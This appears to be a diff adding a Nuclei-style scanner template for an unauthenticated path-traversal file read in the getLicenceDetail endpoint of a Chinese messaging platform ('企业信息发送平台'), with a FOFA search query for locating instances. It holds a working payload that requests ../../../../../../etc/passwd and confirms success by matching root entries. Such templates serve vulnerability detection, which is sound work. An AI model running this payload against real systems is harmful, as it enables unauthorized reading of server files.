@@ -1,0 +1,40 @@
+id: qiye-xinxi-fasong-pingtai-getlicencedetail-file-read
+
+info:
+  name: 企业信息发送平台 getLicenceDetail 任意文件读取漏洞
+  author: Tjpan
+  severity: high
+  classification:
+    cwe-id:
+      - 22
+      - 200
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 7.5
+  tags: qiye-xinxi-fasong-pingtai, getLicenceDetail, path-traversal, file-read, unauth
+  metadata:
+    fofa-query: fid="G+ad9wy/zlkrmbSKJo9x+Q=="
+    product: 企业信息发送平台
+    vendor: 企业信息发送平台
+    version: "未知"
+
+http:
+  - raw:
+      - |
+        POST /getLicenceDetail HTTP/1.1
+        Host: {{Hostname}}
+        Accept-Language: zh-CN,zh;q=0.9
+        Accept: application/json, text/plain, */*
+        X-Requested-With: XMLHttpRequest
+        X-Access-Token: undefined
+        X-Access-SessionId: undefined
+        Content-Type: application/x-www-form-urlencoded
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/149.0.0.0 Safari/537.36
+        Connection: keep-alive
+
+        fileName=../../../../../../etc/passwd
+
+    # fileName 参数未做路径穿越过滤，越过应用根目录读取 /etc/passwd 等系统文件
+    matchers:
+      - type: dsl
+        dsl:
+          - status_code == 200 && regex('root:.*:0:0:', body)
